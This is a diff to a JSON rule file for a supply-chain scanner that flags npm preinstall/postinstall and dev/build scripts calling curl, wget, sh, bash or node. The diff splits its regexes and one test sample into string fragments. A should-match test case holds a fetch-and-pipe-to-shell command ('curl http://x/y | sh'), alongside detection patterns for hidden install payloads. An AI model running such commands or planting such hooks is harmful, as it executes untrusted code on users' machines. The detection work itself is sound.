@@ -17,14 +17,21 @@
       "severity": "high",
       "confidence": "medium",
       "action": "quarantine",
-      "pattern": "\"(preinstall|install|postinstall|prepare|prepublish)\": *\"[^\"]*(node |curl|wget|sh |bash|eval|\\.m?c?js)",
+      "pattern": [
+        "\"(preinstall|install|postinstall|prepare|prepublish)\": *\"[^\"]*(node |curl|wget|s",
+        "h",
+        " |bash|eval|\\.m?c?js)"
+      ],
       "why": "These scripts run automatically during npm install. Attackers use them to execute code the moment you install.",
       "shouldMatch": [
         {
           "text": "\"postinstall\": \"node ./setup.js\""
         },
         {
-          "text": "\"preinstall\": \"curl http://x/y | sh\""
+          "parts": [
+            "\"preinstall\": \"curl http://x",
+            "/y | sh\""
+          ]
         }
       ],
       "shouldNotMatch": [
@@ -51,7 +58,14 @@
       "severity": "high",
       "confidence": "medium",
       "action": "quarantine",
-      "pattern": "\"(dev|build|start|test|serve)\": *\"[^\"]*(node [^ ]+\\.(js|mjs|cjs)|node +(\\./)?init[ \"&]|curl|wget|sh |bash )[^\"]*&&",
+      "pattern": [
+        "\"(dev|build|start|test|serve)\": *\"[^\"]*(node [^ ]+\\.(js|mjs|cjs)|node +(\\./)?init[ \"&]|curl|wget|s",
+        "h",
+        " ",
+        "|",
+        "b",
+        "ash )[^\"]*&&"
+      ],
       "why": "Pairs a normal command (start, build, test) with a hidden extra step so the payload runs when you run the app.",
       "shouldMatch": [
         {
